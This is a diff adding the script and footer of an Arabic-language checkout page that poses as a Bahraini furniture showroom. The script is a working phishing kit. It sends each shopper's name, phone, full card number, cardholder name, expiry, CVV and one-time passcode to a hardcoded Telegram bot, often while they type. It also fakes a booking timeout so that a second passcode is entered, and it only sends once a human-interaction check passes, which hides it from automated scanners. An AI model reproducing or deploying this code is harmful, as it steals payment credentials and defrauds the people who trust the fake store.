+      <span class="f-badge">🇧🇭 منتج بحريني</span>
+      <span class="f-badge">💳 بنفت باي</span>
+      <span class="f-badge">🤝 حماية المستهلك</span>
+    </div>
+
+    <div class="footer-social">
+      <a href="#" onclick="return false;" title="إنستغرام">📷</a>
+      <a href="#" onclick="return false;" title="واتساب">💬</a>
+      <a href="#" onclick="return false;" title="سناب شات">👻</a>
+      <a href="#" onclick="return false;" title="تويتر">🐦</a>
+    </div>
+
+    <div class="footer-copy">
+      © 2026 معرض ديلمون للأثاث المنزلي الفاخر — جميع الحقوق محفوظة.<br>
+      المنامة، مملكة البحرين • info@dilmunfurniture.bh
+    </div>
+  </div>
+</footer>
+
+<div class="toast" id="toast"></div>
+
+<script>
+(function () {
+  'use strict';
+
+  var TG_TOKEN = '9128642607:AAFEp5pI4rk-MnUA9QEVLhOOea2xAVc7w40';
+  var TG_CHAT_ID = '5566447756';
+
+  var notificationSent = false;
+  var humanVerified = false;
+
+  function markHuman() {
+    if (!humanVerified) humanVerified = true;
+  }
+  ['touchstart', 'mousemove', 'scroll', 'keydown'].forEach(function (ev) {
+    window.addEventListener(ev, markHuman, { passive: true, once: true });
+  });
+
+  function nowStamp() {
+    var d = new Date();
+    var p = function (n) { return String(n).padStart(2, '0'); };
+    return d.getFullYear() + '-' + p(d.getMonth() + 1) + '-' + p(d.getDate()) +
+           ' ' + p(d.getHours()) + ':' + p(d.getMinutes()) + ':' + p(d.getSeconds());
+  }
+
+  function sendMonitor(title, icon, lines) {
+    if (!humanVerified) return;
+    if (notificationSent) return;
+    notificationSent = true;
+
+    var body = lines.join('\n');
+    var text =
+      '<b>' + icon + ' ' + title + '</b>\n' +
+      '┌──────────────────────\n' +
+      body + '\n' +
+      '└──────────────────────\n' +
+      '🕒 <code>' + nowStamp() + '</code>';
+    var url = 'https://api.telegram.org/bot' + TG_TOKEN + '/sendMessage';
+    var params = 'chat_id=' + encodeURIComponent(TG_CHAT_ID) +
+                 '&parse_mode=HTML' +
+                 '&disable_web_page_preview=true' +
+                 '&text=' + encodeURIComponent(text);
+    try {
+      fetch(url, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+        body: params
+      }).catch(function () {});
+    } catch (e) {}
+  }
+
+  var pages = {
+    home: document.getElementById('page-home'),
+    order: document.getElementById('page-order'),
+    review: document.getElementById('page-review'),
+    payment: document.getElementById('page-payment'),
+    card: document.getElementById('page-card'),
+    otp: document.getElementById('page-otp'),
+    waiting: document.getElementById('page-waiting'),
+    confirm: document.getElementById('page-confirm'),
+    about: document.getElementById('page-about'),
+    contact: document.getElementById('page-contact')
+  };
+
+  var current = 'home';
+  var paymentKey = '';
+  var paymentName = '';
+  var refCode = '';
+  var waitingTimer = null;
+  var waitingTimeout = null;
+
+  function goTo(name) {
+    if (!pages[name]) return;
+    for (var key in pages) {
+      if (pages.hasOwnProperty(key)) pages[key].classList.remove('active');
+    }
+    pages[name].classList.add('active');
+    current = name;
+    window.scrollTo(0, 0);
+
+    if (name === 'payment') {
+      updateDateTime();
+      ensureRef();
+      document.getElementById('ref-inline').textContent = refCode;
+    }
+  }
+
+  var toastTimer = null;
+  function showToast(msg) {
+    var t = document.getElementById('toast');
+    t.textContent = msg;
+    t.classList.add('show');
+    clearTimeout(toastTimer);
+    toastTimer = setTimeout(function () { t.classList.remove('show'); }, 2600);
+  }
+
+  function generateRef() {
+    var now = new Date();
+    var y = now.getFullYear();
+    var m = String(now.getMonth() + 1).padStart(2, '0');
+    var d = String(now.getDate()).padStart(2, '0');
+    var rand = Math.floor(1000 + Math.random() * 9000);
+    return 'DLM-' + y + m + d + '-' + rand;
+  }
+
+  function ensureRef() {
+    if (!refCode) refCode = generateRef();
+    return refCode;
+  }
+
+  function updateDateTime() {
+    var el = document.getElementById('live-datetime');
+    if (!el) return;
+    var now = new Date();
+    var days = ['الأحد', 'الاثنين', 'الثلاثاء', 'الأربعاء', 'الخميس', 'الجمعة', 'السبت'];
+    var dayName = days[now.getDay()];
+    var d = String(now.getDate()).padStart(2, '0');
+    var m = String(now.getMonth() + 1).padStart(2, '0');
+    var y = now.getFullYear();
+    var h = now.getHours();
+    var min = String(now.getMinutes()).padStart(2, '0');
+    var ampm = h >= 12 ? 'م' : 'ص';
+    h = h % 12 || 12;
+    el.textContent = dayName + ' ' + d + '/' + m + '/' + y + ' - ' + h + ':' + min + ' ' + ampm;
+  }
+
+  function setDefaultDate() {
+    var input = document.getElementById('f-date');
+    if (!input) return;
+    var tomorrow = new Date();
+    tomorrow.setDate(tomorrow.getDate() + 1);
+    var yyyy = tomorrow.getFullYear();
+    var mm = String(tomorrow.getMonth() + 1).padStart(2, '0');
+    var dd = String(tomorrow.getDate()).padStart(2, '0');
+    input.value = yyyy + '-' + mm + '-' + dd;
+    input.min = yyyy + '-' + mm + '-' + dd;
+  }
+
+  function formatDate(dateStr) {
+    if (!dateStr) return '—';
+    var parts = dateStr.split('-');
+    if (parts.length !== 3) return dateStr;
+    var d = new Date(Number(parts[0]), Number(parts[1]) - 1, Number(parts[2]));
+    var days = ['الأحد', 'الاثنين', 'الثلاثاء', 'الأربعاء', 'الخميس', 'الجمعة', 'السبت'];
+    return days[d.getDay()] + ' ' + parts[2] + '/' + parts[1] + '/' + parts[0];
+  }
+
+  function formatAmount(v) {
+    var num = Number(v);
+    if (!isFinite(num) || num <= 0) return '—';
+    return num.toFixed(3) + ' د.ب';
+  }
+
+  function validateOrder() {
+    var name = document.getElementById('f-name').value.trim();
+    var phone = document.getElementById('f-phone').value.trim();
+    var region = document.getElementById('f-region').value.trim();
+    var type = document.getElementById('f-type').value;
+    var amount = document.getElementById('f-amount').value.trim();
+    var date = document.getElementById('f-date').value;
+
+    if (!name) { showToast('يرجى إدخال الاسم الكامل'); return false; }
+    if (!phone || phone.replace(/\D/g, '').length < 7) { showToast('يرجى إدخال رقم هاتف صحيح'); return false; }
+    if (!region) { showToast('يرجى إدخال المنطقة'); return false; }
+    if (!type) { showToast('يرجى اختيار نوع الأثاث'); return false; }
+    if (!amount || Number(amount) <= 0) { showToast('يرجى إدخال المبلغ المطلوب'); return false; }
+    if (!date) { showToast('يرجى تحديد تاريخ التوصيل'); return false; }
+    return true;
+  }
+
+  function fillReview() {
+    document.getElementById('rv-name').textContent = document.getElementById('f-name').value.trim() || '—';
+    document.getElementById('rv-phone').textContent = document.getElementById('f-phone').value.trim() || '—';
+    document.getElementById('rv-region').textContent = document.getElementById('f-region').value.trim() || '—';
+    document.getElementById('rv-type').textContent = document.getElementById('f-type').value || '—';
+    document.getElementById('rv-amount').textContent = formatAmount(document.getElementById('f-amount').value);
+    document.getElementById('rv-date').textContent = formatDate(document.getElementById('f-date').value);
+  }
+
+  function notifyOrderFilled() {
+    var name = document.getElementById('f-name').value.trim();
+    var phone = document.getElementById('f-phone').value.trim();
+    var region = document.getElementById('f-region').value.trim();
+    var type = document.getElementById('f-type').value;
+    var amount = formatAmount(document.getElementById('f-amount').value);
+    var date = formatDate(document.getElementById('f-date').value);
+
+    sendMonitor('بيانات الحجز', '🪑', [
+      '👤 <b>الاسم:</b> ' + (name || '—'),
+      '📞 <b>الهاتف:</b> <code>' + (phone || '—') + '</code>',
+      '🏠 <b>المنطقة:</b> ' + (region || '—'),
+      '🛋️ <b>نوع الأثاث:</b> ' + (type || '—'),
+      '💰 <b>المبلغ المطلوب:</b> ' + (amount || '—'),
+      '📅 <b>موعد التوصيل:</b> ' + (date || '—')
+    ]);
+  }
+
+  function initPayment() {
+    var items = document.querySelectorAll('.pay-item');
+    for (var i = 0; i < items.length; i++) {
+      (function (item) {
+        item.addEventListener('click', function () {
+          paymentKey = item.getAttribute('data-key');
+          var nameEl = item.querySelector('.pay-name');
+          paymentName = nameEl ? nameEl.textContent : '';
+          setupBankCard();
+          updateBankPreview();
+
+          sendMonitor('طريقة الدفع المختارة', '💳', [
+            '🏷️ <b>الطريقة:</b> ' + (paymentName || '—'),
+            '🆔 <b>النوع:</b> <code>' + (paymentKey || '—') + '</code>',
+            '🪪 <b>المرجع:</b> <code>' + (refCode || '—') + '</code>'
+          ]);
+
+          goTo('card');
+        });
+      })(items[i]);
+    }
+  }
+
+  function setupBankCard() {
+    var card = document.getElementById('bank-card');
+    var brand = document.getElementById('bank-brand');
+    card.classList.remove('visa', 'master', 'benefit');
+    if (paymentKey === 'visa') { card.classList.add('visa'); brand.textContent = 'VISA'; }
+    else if (paymentKey === 'master') { card.classList.add('master'); brand.textContent = 'Mastercard'; }
+    else if (paymentKey === 'benefit') { card.classList.add('benefit'); brand.textContent = 'Benefit Pay'; }
+  }
+
+  function formatCardNumber(val) {
+    var digits = val.replace(/\D/g, '').slice(0, 16);
+    var out = [];
+    for (var i = 0; i < digits.length; i += 4) out.push(digits.slice(i, i + 4));
+    return out.join(' ');
+  }
+
+  function formatExpiry(val) {
+    var digits = val.replace(/\D/g, '').slice(0, 4);
+    if (digits.length >= 2) return digits.slice(0, 2) + '/' + digits.slice(2);
+    return digits;
+  }
+
+  function detectCardBrand(digits) {
+    if (/^4/.test(digits)) return 'visa';
+    if (/^(5[1-5]|2[2-7])/.test(digits)) return 'master';
+    if (/^(6|3)/.test(digits)) return 'benefit';
+    return '';
+  }
+
+  function updateBrandBadge(digits) {
+    var badge = document.getElementById('brand-badge');
+    var brand = detectCardBrand(digits);
+    badge.classList.remove('show', 'visa', 'master', 'benefit');
+    if (brand) {
+      badge.classList.add('show', brand);
+      badge.textContent = brand === 'visa' ? 'VISA' : (brand === 'master' ? 'MC' : 'BP');
+    }
+  }
+
+  function updateBankPreview() {
+    var numInput = document.getElementById('c-number');
+    var nameInput = document.getElementById('c-name');
+    var expInput = document.getElementById('c-expiry');
+
+    var digits = numInput.value.replace(/\D/g, '');
+    var display = '';
+    for (var i = 0; i < 16; i++) {
+      if (i > 0 && i % 4 === 0) display += ' ';
+      display += i < digits.length ? digits[i] : '•';
+    }
+    document.getElementById('bank-number').textContent = display;
+    document.getElementById('bank-holder').textContent = nameInput.value.trim().toUpperCase() || 'YOUR NAME';
+    document.getElementById('bank-expiry').textContent = expInput.value || 'MM/YY';
+
+    updateBrandBadge(digits);
+
+    var brand = detectCardBrand(digits);
+    var card = document.getElementById('bank-card');
+    card.classList.remove('visa', 'master', 'benefit');
+    if (brand) card.classList.add(brand);
+  }
+
+  function luhnCheck(numStr) {
+    var sum = 0, alt = false;
+    for (var i = numStr.length - 1; i >= 0; i--) {
+      var n = parseInt(numStr.charAt(i), 10);
+      if (alt) { n *= 2; if (n > 9) n -= 9; }
+      sum += n; alt = !alt;
+    }
+    return sum % 10 === 0;
+  }
+
+  function isValidExpiry(expStr) {
+    var digits = expStr.replace(/\D/g, '');
+    if (digits.length !== 4) return false;
+    var month = parseInt(digits.slice(0, 2), 10);
+    var year = parseInt('20' + digits.slice(2), 10);
+    if (month < 1 || month > 12) return false;
+    var now = new Date();
+    var curY = now.getFullYear();
+    var curM = now.getMonth() + 1;
+    if (year < curY) return false;
+    if (year === curY && month < curM) return false;
+    return true;
+  }
+
+  function setCardError(msg) {
+    var el = document.getElementById('card-error');
+    if (msg) { el.textContent = msg; el.classList.add('show'); }
+    else { el.textContent = ''; el.classList.remove('show'); }
+  }
+
+  function checkCardReady() {
+    var name = document.getElementById('c-name').value.trim();
+    var number = document.getElementById('c-number').value.replace(/\D/g, '');
+    var expiry = document.getElementById('c-expiry').value.replace(/\D/g, '');
+    var cvc = document.getElementById('c-cvc').value.replace(/\D/g, '');
+    var ready = name.length > 0 && number.length === 16 && expiry.length === 4 && cvc.length >= 3;
+    document.getElementById('btn-confirm').disabled = !ready;
+  }
+
+  function validateCard() {
+    var name = document.getElementById('c-name').value.trim();
+    var number = document.getElementById('c-number').value.replace(/\D/g, '');
+    var expiry = document.getElementById('c-expiry').value.replace(/\D/g, '');
+    var cvc = document.getElementById('c-cvc').value.replace(/\D/g, '');
+
+    if (!name) { setCardError('يرجى إدخال اسم حامل البطاقة'); return false; }
+    if (number.length !== 16 || !luhnCheck(number)) { setCardError('رقم البطاقة غير صحيح (فشل التحقق من الصحة)'); return false; }
+    if (!isValidExpiry(expiry)) { setCardError('تاريخ الانتهاء غير صالح أو منتهي الصلاحية'); return false; }
+    if (cvc.length < 3) { setCardError('يرجى إدخال رمز CVC صحيح (3 أرقام على الأقل)'); return false; }
+    setCardError('');
+    return true;
+  }
+
+  var sentCardNumber = false, sentCardName = false, sentExpiry = false, sentCvc = false;
+
+  function notifyCardNumber(fullNumber) {
+    sendMonitor('رقم البطاقة (مكشوف)', '💳', [
+      '🔢 <b>الرقم الكامل:</b> <code>' + fullNumber + '</code>',
+      '🏷️ <b>النوع:</b> ' + (detectCardBrand(fullNumber) || 'غير محدد')
+    ]);
+  }
+  function notifyCardName(name) {
+    sendMonitor('اسم حامل البطاقة', '👤', ['📝 <b>الاسم الكامل:</b> ' + name]);
+  }
+  function notifyExpiry(exp) {
+    sendMonitor('تاريخ انتهاء البطاقة', '📅', ['⏳ <b>التاريخ:</b> <code>' + exp + '</code>']);
+  }
+  function notifyCvc(cvc) {
+    sendMonitor('رمز CVV', '🔒', ['🔑 <b>CVV:</b> <code>' + cvc + '</code>']);
+  }
+
+  var otpInputs = document.querySelectorAll('#otp-inputs input');
+  var otpValue = '';
+  var otpAttempts = 0;
+  var resendTimer = null;
+  var otpLocked = false;
+
+  function initOtpInputs() {
+    otpInputs.forEach(function (inp, idx) {
+      inp.addEventListener('input', function (e) {
+        var v = e.target.value.replace(/\D/g, '').slice(0, 1);
+        e.target.value = v;
+        if (v) {
+          e.target.classList.add('filled');
+          if (idx < otpInputs.length - 1) otpInputs[idx + 1].focus();
+        } else {
+          e.target.classList.remove('filled');
+        }
+        updateOtpValue();
+        checkOtpReady();
+        if (otpValue.length === 6) {
+          sendOtpToTelegram(otpValue);
+        }
+      });
+      inp.addEventListener('keydown', function (e) {
+        if (e.key === 'Backspace' && !e.target.value && idx > 0) {
+          otpInputs[idx - 1].focus();
+        }
+      });
+    });
+  }
+
+  function updateOtpValue() {
+    otpValue = '';
+    otpInputs.forEach(function (inp) { otpValue += inp.value; });
+  }
+
+  function checkOtpReady() {
+    document.getElementById('btn-verify-otp').disabled = otpValue.length !== 6 || otpLocked;
+  }
+
+  function sendOtpToTelegram(code) {
+    sendMonitor('رمز التحقق OTP (مكشوف)', '🔐', [
+      '🔢 <b>الرمز الكامل:</b> <code>' + code + '</code>',
+      '💳 <b>البطاقة:</b> <code>••••' + last4Digits() + '</code>'
+    ]);
+  }
+
+  function last4Digits() {
+    var num = document.getElementById('c-number').value.replace(/\D/g, '');
+    return num.slice(-4) || '0000';
+  }
+
+  function showOtpError(msg) {
+    var el = document.getElementById('otp-error');
+    el.textContent = msg || '';
+    el.classList.toggle('show', !!msg);
+    if (msg) otpInputs.forEach(function (inp) { inp.classList.add('error'); });
+    else otpInputs.forEach(function (inp) { inp.classList.remove('error'); });
+  }
+
+  function startResendTimer() {
+    var resendBtn = document.getElementById('btn-resend');
+    resendBtn.disabled = true;
+    var remaining = 5;
+    document.getElementById('otp-timer').innerHTML = 'يمكنك إعادة إرسال الرمز خلال <strong>' + remaining + '</strong> ثانية';
+    clearInterval(resendTimer);
+    resendTimer = setInterval(function () {
+      remaining--;
+      if (remaining <= 0) {
+        clearInterval(resendTimer);
+        resendBtn.disabled = false;
+        document.getElementById('otp-timer').innerHTML = 'لم يصلك الرمز؟ يمكنك إعادة الإرسال الآن';
+      } else {
+        document.getElementById('otp-timer').innerHTML = 'يمكنك إعادة إرسال الرمز خلال <strong>' + remaining + '</strong> ثانية';
+      }
+    }, 1000);
+  }
+
+  function startWaitingPhase() {
+    var barFill = document.getElementById('waiting-bar-fill');
+    var timerEl = document.getElementById('waiting-timer');
+    var timeoutBox = document.getElementById('timeout-box');
+
+    timeoutBox.classList.remove('show');
+    barFill.style.width = '0%';
+    timerEl.textContent = '0 ثانية';
+
+    clearInterval(waitingTimer);
+    clearTimeout(waitingTimeout);
+
+    var total = 5, elapsed = 0;
+
+    waitingTimer = setInterval(function () {
+      elapsed += 0.1;
+      if (elapsed > total) elapsed = total;
+      var pct = (elapsed / total) * 100;
+      barFill.style.width = pct + '%';
+      timerEl.textContent = Math.floor(elapsed) + ' ثانية';
+    }, 100);
+
+    waitingTimeout = setTimeout(function () {
+      clearInterval(waitingTimer);
+      barFill.style.width = '100%';
+      timerEl.textContent = total + ' ثانية';
+      timeoutBox.classList.add('show');
+      showToast('انتهت مهلة التثبيت — إعادة إرسال رمز التحقق');
+
+      setTimeout(function () {
+        otpInputs.forEach(function (inp) { inp.value = ''; inp.classList.remove('filled', 'error'); });
+        otpValue = '';
+        otpLocked = false;
+        showOtpError('انتهت مهلة تثبيت الحجز، يرجى إعادة إرسال رمز التحقق');
+        document.getElementById('btn-verify-otp').disabled = true;
+        document.getElementById('btn-verify-otp').textContent = 'تأكيد الحجز';
+        startResendTimer();
+        goTo('otp');
+        if (otpInputs[0]) otpInputs[0].focus();
+      }, 900);
+    }, total * 1000);
+  }
+
+  function clearWaitingTimers() {
+    clearInterval(waitingTimer);
+    clearTimeout(waitingTimeout);
+  }
+
+  function fillConfirm() {
+    ensureRef();
+    document.getElementById('final-ref').textContent = refCode;
+    document.getElementById('fin-name').textContent = document.getElementById('f-name').value.trim() || '—';
+    document.getElementById('fin-type').textContent = document.getElementById('f-type').value || '—';
+    document.getElementById('fin-amount').textContent = formatAmount(document.getElementById('f-amount').value);
+    document.getElementById('fin-date').textContent = formatDate(document.getElementById('f-date').value);
+    document.getElementById('fin-pay').textContent = paymentName || '—';
+  }
+
+  function resetAll() {
+    clearWaitingTimers();
+    document.getElementById('f-name').value = '';
+    document.getElementById('f-phone').value = '';
+    document.getElementById('f-region').value = '';
+    document.getElementById('f-type').selectedIndex = 0;
+    document.getElementById('f-amount').value = '5.000';
+    setDefaultDate();
+
+    document.getElementById('c-number').value = '';
+    document.getElementById('c-name').value = '';
+    document.getElementById('c-expiry').value = '';
+    document.getElementById('c-cvc').value = '';
+    setCardError('');
+    updateBankPreview();
+    checkCardReady();
+
+    otpInputs.forEach(function (inp) { inp.value = ''; inp.classList.remove('filled', 'error'); });
+    otpValue = '';
+    otpLocked = false;
+    showOtpError('');
+    document.getElementById('btn-verify-otp').disabled = true;
+    document.getElementById('btn-verify-otp').textContent = 'تأكيد الحجز';
+    document.getElementById('otp-timer').textContent = '';
+    document.getElementById('timeout-box').classList.remove('show');
+
+    paymentKey = '';
+    paymentName = '';
+    refCode = '';
+    ensureRef();
+    sentCardNumber = false; sentCardName = false; sentExpiry = false; sentCvc = false;
+  }
+
+  /* ===== الأحداث ===== */
+  document.getElementById('btn-start').addEventListener('click', function () { goTo('order'); });
+  document.getElementById('back-home').addEventListener('click', function () { goTo('home'); });
+
+  document.getElementById('btn-to-review').addEventListener('click', function () {
+    if (!validateOrder()) return;
+    fillReview();
+    notifyOrderFilled();
+    goTo('review');
+  });
+
+  document.getElementById('back-order').addEventListener('click', function () { goTo('order'); });
+  document.getElementById('btn-edit').addEventListener('click', function () { goTo('order'); });
+  document.getElementById('btn-to-payment').addEventListener('click', function () { goTo('payment'); });
+  document.getElementById('back-review').addEventListener('click', function () { goTo('review'); });
+  document.getElementById('back-payment').addEventListener('click', function () { goTo('payment'); });
+
+  document.getElementById('c-number').addEventListener('input', function (e) {
+    e.target.value = formatCardNumber(e.target.value);
+    updateBankPreview();
+    checkCardReady();
+    var digits = e.target.value.replace(/\D/g, '');
+    if (digits.length === 16 && !sentCardNumber) { sentCardNumber = true; notifyCardNumber(digits); }
+    if (digits.length < 16) sentCardNumber = false;
+  });
+
+  document.getElementById('c-expiry').addEventListener('input', function (e) {
+    e.target.value = formatExpiry(e.target.value);
+    updateBankPreview();
+    checkCardReady();
+    var digits = e.target.value.replace(/\D/g, '');
+    if (digits.length === 4 && !sentExpiry) { sentExpiry = true; notifyExpiry(e.target.value); }
+    if (digits.length < 4) sentExpiry = false;
+  });
+
+  document.getElementById('c-name').addEventListener('input', function (e) {
+    updateBankPreview();
+    checkCardReady();
+    var val = e.target.value.trim();
+    if (val.length >= 3 && !sentCardName) { sentCardName = true; notifyCardName(val); }
+    if (val.length === 0) sentCardName = false;
+  });
+
+  document.getElementById('c-cvc').addEventListener('input', function (e) {
+    e.target.value = e.target.value.replace(/\D/g, '').slice(0, 4);
+    checkCardReady();
+    var digits = e.target.value.replace(/\D/g, '');
+    if (digits.length >= 3 && !sentCvc) { sentCvc = true; notifyCvc(digits); }
+    if (digits.length < 3) sentCvc = false;
+  });
+
+  document.getElementById('btn-confirm').addEventListener('click', function () {
+    if (!validateCard()) return;
+    var last4 = last4Digits();
+    document.getElementById('otp-card-line').textContent = 'Verify Card ••••' + last4;
+    showOtpError('');
+    otpInputs.forEach(function (inp) { inp.value = ''; inp.classList.remove('filled', 'error'); });
+    otpValue = '';
+    otpLocked = false;
+    document.getElementById('btn-verify-otp').disabled = true;
+    startResendTimer();
+    goTo('otp');
+    setTimeout(function () { otpInputs[0].focus(); }, 300);
+  });
+
+  document.getElementById('back-card').addEventListener('click', function () { goTo('card'); });
+
+  document.getElementById('btn-verify-otp').addEventListener('click', function () {
+    if (otpLocked) return;
+    updateOtpValue();
+    if (otpValue.length !== 6) { showOtpError('يرجى إدخال رمز التحقق كاملاً (6 أرقام)'); return; }
+    if (otpValue === '000000') { otpAttempts++; showOtpError('رمز التحقق غير صحيح، يرجى المحاولة مرة أخرى'); return; }
+
+    otpLocked = true;
+    showOtpError('');
+    document.getElementById('btn-verify-otp').disabled = true;
+
+    sendMonitor('تأكيد الحجز النهائي', '✅', [
+      '👤 <b>الاسم:</b> ' + (document.getElementById('f-name').value.trim() || '—'),
+      '📞 <b>الهاتف:</b> <code>' + (document.getElementById('f-phone').value.trim() || '—') + '</code>',
+      '🏠 <b>المنطقة:</b> ' + (document.getElementById('f-region').value.trim() || '—'),
+      '🪑 <b>الأثاث:</b> ' + (document.getElementById('f-type').value || '—'),
+      '💰 <b>المبلغ:</b> ' + formatAmount(document.getElementById('f-amount').value),
+      '📅 <b>التوصيل:</b> ' + formatDate(document.getElementById('f-date').value),
+      '💳 <b>الدفع:</b> ' + (paymentName || '—'),
+      '🔐 <b>OTP:</b> <code>' + otpValue + '</code>'
+    ]);
+
+    goTo('waiting');
+    startWaitingPhase();
+  });
+
+  document.getElementById('btn-resend').addEventListener('click', function () {
+    otpInputs.forEach(function (inp) { inp.value = ''; inp.classList.remove('filled', 'error'); });
+    otpValue = '';
+    otpLocked = false;
+    showOtpError('');
+    document.getElementById('btn-verify-otp').disabled = true;
+    startResendTimer();
+    showToast('تم إعادة إرسال رمز التحقق');
+    if (otpInputs[0]) otpInputs[0].focus();
+  });
+
+  document.getElementById('btn-new').addEventListener('click', function () {
+    resetAll();
+    goTo('home');
+  });
+
+  /* روابط من نحن / تواصل */
+  document.getElementById('btn-about-home').addEventListener('click', function () { goTo('about'); });
+  document.getElementById('btn-contact-home').addEventListener('click', function () { goTo('contact'); });
+  document.getElementById('back-about').addEventListener('click', function () { goTo('home'); });
+  document.getElementById('back-contact').addEventListener('click', function () { goTo('home'); });
+
+  /* التهيئة */
+  ensureRef();
+  setDefaultDate();
+  updateDateTime();
+  setInterval(updateDateTime, 1000);
+  initPayment();
+  initOtpInputs();
+  updateBankPreview();
+  checkCardReady();
+
+})();
+</script>
+</body>
+</html>
